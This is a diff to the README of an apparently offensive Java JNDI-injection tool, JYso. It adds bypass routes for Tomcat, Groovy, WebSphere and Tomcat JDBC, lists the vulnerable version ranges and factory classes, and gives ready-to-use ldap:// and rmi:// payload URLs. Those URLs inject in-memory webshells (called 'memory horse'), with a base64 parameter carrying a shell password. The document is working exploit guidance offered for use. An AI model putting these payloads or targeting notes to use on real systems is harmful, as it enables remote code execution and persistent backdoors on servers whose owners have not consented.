@@ -5,9 +5,22 @@
 Two injection methods:
 
 - Supports reference to remote class loading mode (Basic routing)
+  - Oracle JDK 11.0.1, 8u191, 7u201, and 6u211 and later versions, in order to limit the JNDI utilization of the LDAP protocol, the default value of the system property com.sun.jndi.ldap.object.trustURLCodebase is set to false, that is, it is not enabled by default. Allow LDAP to load objectfactory classes from remote addresses
 - Support local factory class loading mode (TomcatBypass routing)
+  - The forceString option has been removed as a security enhancement measure after 9.0.63
+  - tomcat-embed-core || tomcat-catalina <= 9.0.62 (Spring Boot Starter Tomcat <= 2.6.7) available
 - GroovyBypass routing
+  - Construct command execution through groovy.lang.GroovyShell
 - WebsphereBypass routing
+  - Loading through the com.ibm.ws.client.applicationclient.ClientJ2CCFFactory constructor
+- TomcatJdbc routing
+    - optional factoryType
+        - org.apache.tomcat.dbcp.dbcp2.BasicDataSourceFactory
+        - org.apache.tomcat.dbcp.dbcp.BasicDataSourceFactory
+        - org.apache.commons.dbcp2.BasicDataSourceFactory
+        - org.apache.commons.dbcp.BasicDataSourceFactory
+        - com.alibaba.druid.pool.DruidDataSourceFactory
+        - org.apache.tomcat.jdbc.pool.DataSourceFactory
 
 Use ```java -jar JYso-[version].jar -j -h``` to view parameter descriptions, where the ```--ip`` parameter is a required parameter
 
@@ -216,8 +229,20 @@ Memory horse:
 ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[M-MS-MemShellClass-...]/shell/base64params
 ```
 
+For TomcatJdbc routing:
 ```
-rmi://127.0.0.1:1099/M-MS-RFMSFromThreadF-..#params
+jndi:ldap://127.0.0.1:1389/TomcatJdbc/M-EX-MS-TSMSFromJMXS/org.apache.tomcat.jdbc.pool.DataSourceFactory/shell/LXB3IDEyMzQ1Ng==
+```
+
+For TomcatBypass routing Basic routing:
+
+```
+jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-MS-TSMSFromJMXS/shell/LXB3IDEyMzQ1Ng==
+```
+
+In case of RMI
+```
+rmi://127.0.0.1:1099/M-EX-MS-RFMSFromThreadF-..#params
 ```
 
 + ysoserial
